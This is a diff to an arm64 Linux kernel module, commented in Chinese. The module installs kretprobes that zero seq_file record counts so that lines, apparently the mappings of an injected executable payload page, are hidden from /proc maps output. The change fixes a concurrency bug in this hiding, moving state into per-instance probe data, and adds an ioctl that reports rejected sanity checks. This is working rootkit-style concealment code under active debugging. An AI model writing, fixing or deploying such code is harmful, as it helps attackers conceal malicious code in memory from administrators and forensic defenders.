@@ -69,6 +69,8 @@ static unsigned long rwx_hits;
 static unsigned long hidden_lines;
 static int probe_shows;
 static unsigned long ref_hits;   /* 对照探针 getpid 命中数 */
+static unsigned long bad_size;
+static unsigned long bad_cnt;
 
 /* ioctl: type = 'F', nr 见 FSD_CMD_* */
 #define FSD_CMD_PING    0   /* 返回魔数，证明 fd -> fops -> ioctl 全链通 */
@@ -82,6 +84,7 @@ static unsigned long ref_hits;   /* 对照探针 getpid 命中数 */
 #define FSD_CMD_TRACKED 8   /* arg=(pid<<8)|fd：查询该 fd 是否被追踪 */
 #define FSD_CMD_HIDESTAT 9  /* 返回 (hidden<<24)|(mapped<<16)|(entered&0xffff) */
 #define FSD_CMD_REFHITS  10 /* 对照探针（getpid）命中次数 */
+#define FSD_CMD_BADSTAT  11 /* (bad_cnt<<16)|bad_size：校验拒掉的次数 */
 
 /* ---- 隐藏层：只记录要隐藏掉的地址/特征，具体过滤在各 kprobe 回调里 ---- */
 static unsigned long hide_page;      /* 已执行的 payload 页 base（0 = 无） */
@@ -195,12 +198,14 @@ static long fsd_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 		fsd_hide_remove();
 		return 0;
 	case FSD_CMD_HIDESTAT:
-		/* 返回几个计数器，用户态能判断 entry_handler 是否被调 */
+		/* (hidden&0xff)<<24 | (mapped&0xff)<<16 | (entered&0xffff) */
 		return (int)(entered & 0xffff) |
 		       ((int)((mapped_hits & 0xff) << 16)) |
 		       ((int)((hidden_lines & 0xff) << 24));
 	case FSD_CMD_REFHITS:
 		return (int)(ref_hits & 0x7fffffff);
+	case FSD_CMD_BADSTAT:
+		return (int)(bad_size & 0xffff) | ((int)((bad_cnt & 0xffff) << 16));
 	case FSD_CMD_TRACKED:
 		/* arg = (pid << 8) | fd，返回 1/0，给用户态确认追踪状态 */
 		return fsd_track_is((int)(arg >> 8), (int)(arg & 0xff)) ? 1 : 0;
@@ -439,8 +444,6 @@ static bool hide_armed;
 #define SEQ_COUNT_OFF 0x18UL
 
 static bool hide_armed;
-static unsigned long target_seq;
-static int target_flag;
 
 /*
  * entry_handler 签名与 pre_handler 不同：
@@ -452,8 +455,9 @@ static int fsd_kp_map_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 	unsigned long m = regs->regs[0];
 	unsigned long vma = regs->regs[1];
 	unsigned long flags;
+	unsigned long *slot = (unsigned long *)ri->data;
 
-	(void)ri;
+	slot[0] = 0;
 	entered++;
 	if (!vma || !m)
 		return 1;
@@ -477,8 +481,7 @@ static int fsd_kp_map_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 		return 1;
 
 	mapped_hits++;
-	target_seq = m;
-	target_flag = 1;
+	slot[0] = m;
 	return 0;
 }
 
@@ -488,25 +491,34 @@ static int fsd_kr_map_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 	unsigned long m;
 	unsigned long *pcnt;
 	unsigned long size, from;
+	unsigned long *slot = (unsigned long *)ri->data;
 
-	(void)ri;
-	if (!target_flag)
+	(void)regs;
+	/*
+	 * 状态必须走 ri->data，不能用全局变量：entry_handler 会被多个线程
+	 * 并发调用，全局 flag 会互相覆盖（本机实测：mapped=74 但 hidden=0）。
+	 */
+	if (!slot || !slot[0])
 		return 0;
-	target_flag = 0;
+	m = slot[0];
+	slot[0] = 0;
 
-	m = target_seq;
 	if (!m)
 		return 0;
 
 	/* 合理性校验：size/from 必须像 seq_file 的值 */
 	size = *(unsigned long *)(m + 0x8);
 	from = *(unsigned long *)(m + 0x10);
-	if (size == 0 || size > (1UL << 24) || from > size)
+	if (size == 0 || size > (1UL << 24) || from > size) {
+		bad_size++;
 		return 0;
+	}
 
 	pcnt = (unsigned long *)(m + SEQ_COUNT_OFF);
-	if (*pcnt > size)
+	if (*pcnt > size) {
+		bad_cnt++;
 		return 0;
+	}
 
 	*pcnt = 0;          /* 空记录 → 被 seq_read_iter 跳过 */
 	hidden_lines++;
@@ -534,6 +546,7 @@ static struct kretprobe kr_map = {
 	.entry_handler = NULL,   /* 运行期填 fsd_kp_map_pre */
 	.handler = NULL,         /* 运行期填 fsd_kr_map_ret */
 	.maxactive = 64,
+	.data_size = 8,   /* ri->data 里存 m 指针 */
 };
 
 /*
